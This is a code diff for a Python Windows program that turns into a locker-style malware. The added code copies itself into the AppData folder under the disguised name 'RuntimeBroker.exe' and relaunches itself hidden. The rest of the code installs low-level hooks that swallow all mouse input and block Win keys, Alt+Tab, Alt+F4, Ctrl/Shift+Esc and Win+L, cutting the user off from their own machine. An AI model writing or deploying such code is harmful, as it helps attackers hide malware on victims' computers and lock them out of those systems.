@@ -1,6 +1,46 @@
 import ctypes
 from ctypes import wintypes
 import tkinter as tk
+import os
+import sys
+import shutil
+import subprocess
+
+ENV_VAR = "AppData"                    
+TARGET_NAME = "RuntimeBroker.exe"      
+SUB_FOLDER = "Microsoft\\Windows\\Runtime"  
+
+def get_target_path():
+    base = os.environ.get(ENV_VAR)
+    if not base:
+        base = os.environ.get("TEMP", os.path.expanduser("~"))
+    folder = os.path.join(base, SUB_FOLDER)
+    os.makedirs(folder, exist_ok=True)
+    return os.path.join(folder, TARGET_NAME)
+
+def self_copy_and_relaunch():
+    target = get_target_path()
+    current = os.path.abspath(sys.executable if getattr(sys, "frozen", False) else sys.argv[0])
+
+    if os.path.abspath(current).lower() == os.path.abspath(target).lower():
+        return False
+
+    try:
+        if not (os.path.exists(target) and os.path.samefile(current, target)):
+            shutil.copy2(current, target)
+
+        creationflags = 0
+        if os.name == "nt":
+            creationflags = subprocess.CREATE_NO_WINDOW
+        subprocess.Popen([target], creationflags=creationflags, close_fds=True)
+        return True
+    except Exception as e:
+        print(f"[!] Self-copy failed: {e}")
+        return False
+
+if self_copy_and_relaunch():
+    sys.exit(0)
+# ---------------------------------------
 
 user32 = ctypes.WinDLL('user32', use_last_error=True)
 kernel32 = ctypes.WinDLL('kernel32', use_last_error=True)
@@ -20,37 +60,12 @@ class KBDLLHOOKSTRUCT(ctypes.Structure):
 
 HOOKPROC = ctypes.WINFUNCTYPE(ctypes.c_long, ctypes.c_int, wintypes.WPARAM, wintypes.LPARAM)
 
-# BLOCKED_VK = {
-#     0x5B,  
-#     0x5C,  
-#     0x09,  
-#     0x1B, 
-# }
-
-# def low_level_keyboard_proc(nCode, wParam, lParam):
-#     if nCode == 0: 
-#         kb = ctypes.cast(lParam, ctypes.POINTER(KBDLLHOOKSTRUCT)).contents
-#         vk = kb.vkCode
-
-#         if vk in BLOCKED_VK:
-#             if vk in (0x5B, 0x5C):
-#                 return 1 
-#             if vk == 0x09:
-#                 if user32.GetAsyncKeyState(0x12) & 0x8000:  # VK_MENU (Alt)
-#                     return 1
-#             if vk == 0x1B:
-#                 if (user32.GetAsyncKeyState(0x11) & 0x8000 and
-#                     user32.GetAsyncKeyState(0x10) & 0x8000):  # VK_CONTROL, VK_SHIFT
-#                     return 1
-
-#     return user32.CallNextHookEx(None, nCode, wParam, lParam)
-
 BLOCKED_VK = {
-    0x5B, 0x5C,   
-    0x09,          
-    0x1B,          
-    0x73,          
-    0x4C,          
+    0x5B, 0x5C,   # Win keys
+    0x09,          # Tab
+    0x1B,          # Esc
+    0x73,          # F4
+    0x4C,          # L
 }
 
 def low_level_keyboard_proc(nCode, wParam, lParam):
@@ -60,18 +75,14 @@ def low_level_keyboard_proc(nCode, wParam, lParam):
 
         if vk == 0x73 and (user32.GetAsyncKeyState(0x12) & 0x8000):
             return 1
-
         if vk == 0x4C:
             if (user32.GetAsyncKeyState(0x5B) & 0x8000) or (user32.GetAsyncKeyState(0x5C) & 0x8000):
                 return 1
-
         if vk == 0x1B:
             if (user32.GetAsyncKeyState(0x11) & 0x8000) or (user32.GetAsyncKeyState(0x10) & 0x8000):
                 return 1
-
         if vk in (0x5B, 0x5C):
             return 1
-
         if vk == 0x09:
             if user32.GetAsyncKeyState(0x12) & 0x8000:
                 return 1
@@ -95,17 +106,16 @@ MOUSEPROC = ctypes.WINFUNCTYPE(ctypes.c_long, ctypes.c_int, wintypes.WPARAM, win
 
 def low_level_mouse_proc(nCode, wParam, lParam):
     if nCode == 0:
-        return 1  
+        return 1
     return user32.CallNextHookEx(None, nCode, wParam, lParam)
 
 mouse_proc_ref = MOUSEPROC(low_level_mouse_proc)
 
 def install_mouse_hook():
-    hook = user32.SetWindowsHookExW(
+    return user32.SetWindowsHookExW(
         WH_MOUSE_LL, mouse_proc_ref,
         kernel32.GetModuleHandleW(None), 0
     )
-    return hook
 
 def install_hook():
     hook = user32.SetWindowsHookExW(
